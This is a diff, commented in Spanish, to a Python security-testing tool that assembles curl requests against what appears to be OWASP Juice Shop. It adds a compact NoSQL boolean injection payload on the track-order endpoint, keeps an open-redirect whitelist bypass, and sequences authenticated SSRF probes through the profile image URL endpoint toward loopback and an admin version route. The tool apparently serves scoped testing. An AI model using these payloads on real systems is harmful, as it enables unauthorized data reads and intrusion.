@@ -141,10 +141,13 @@ def acciones_sin_sesion(base: str) -> list[list[str]]:
     sigue redirecciones: la petición va solo al objetivo del contrato.
     """
     return [
-        # NoSQL: control inexistente e inyección booleana de lectura.
+        # NoSQL: control inexistente e inyecciones booleanas de
+        # lectura (con y sin espacios: el $where de marsdb es
+        # sensible al formato según versión).
         _curl(f"{base}/rest/track-order/optimus-inexistente-7f3a"),
         _curl(f"{base}/rest/track-order/"
               "%27%20%7C%7C%20true%20%7C%7C%20%27"),
+        _curl(f"{base}/rest/track-order/%27%7C%7Ctrue%7C%7C%27"),
         # Open redirect: bypass de lista blanca hacia .invalid.
         _curl(f"{base}/redirect?to={DESTINO_MARCADOR}"
               f"?pwned={URL_LISTA_BLANCA}"),
@@ -195,22 +198,35 @@ def acciones_autenticadas(base: str, token: str,
                   "-d", _json_sin_metacaracteres(cuerpo)),
             _curl(f"{base}/api/Feedbacks", *auth),
         ]
-    # SSRF autenticado: solo loopback del propio blanco, mismo puerto.
-    acciones.append(_curl(
-        f"{base}/profile/image/url", "-X", "POST",
-        "-H", "Content-Type: application/json", *auth,
-        "-d", json.dumps(
-            {"imageUrl": f"http://localhost:{puerto}/robots.txt"})))
-    if usuario_id is not None:
-        # El servidor guarda el cuerpo descargado como imagen pública
-        # del usuario: leerlo prueba la descarga interna (full-read).
-        acciones.append(_curl(
+    # SSRF autenticado (Fase 10.1): solo loopback del propio blanco,
+    # mismo puerto. Orden diferencial: control inexistente primero
+    # (en una SPA guarda el index.html, sin marcador interno), se lee
+    # la imagen; después la descarga interna y se lee otra vez. El
+    # marcador robusto es la versión de la API: robots.txt puede
+    # caer en el fallback SPA y no traer User-agent (causa probable
+    # de que la Fase 10 no disparara en la corrida real).
+    def _image_url(url_interna: str) -> list[str]:
+        return _curl(f"{base}/profile/image/url", "-X", "POST",
+                     "-H", "Content-Type: application/json", *auth,
+                     "-d", json.dumps({"imageUrl": url_interna}))
+
+    def _leer_subida() -> list[str] | None:
+        if usuario_id is None:
+            return None
+        return _curl(
             f"{base}/assets/public/images/uploads/{usuario_id}.jpg",
-            *auth))
-    acciones.append(_curl(
-        f"{base}/profile/image/url", "-X", "POST",
-        "-H", "Content-Type: application/json", *auth,
-        "-d", json.dumps({"imageUrl":
-                          f"http://localhost:{puerto}/"
-                          "optimus-inexistente-7f3a.txt"})))
+            *auth)
+
+    acciones.append(_image_url(
+        f"http://localhost:{puerto}/optimus-inexistente-7f3a.txt"))
+    if (lectura := _leer_subida()) is not None:
+        acciones.append(lectura)
+    acciones.append(_image_url(
+        f"http://localhost:{puerto}/rest/admin/application-version"))
+    if (lectura := _leer_subida()) is not None:
+        acciones.append(lectura)
+    acciones.append(_image_url(
+        f"http://localhost:{puerto}/robots.txt"))
+    if (lectura := _leer_subida()) is not None:
+        acciones.append(lectura)
     return acciones
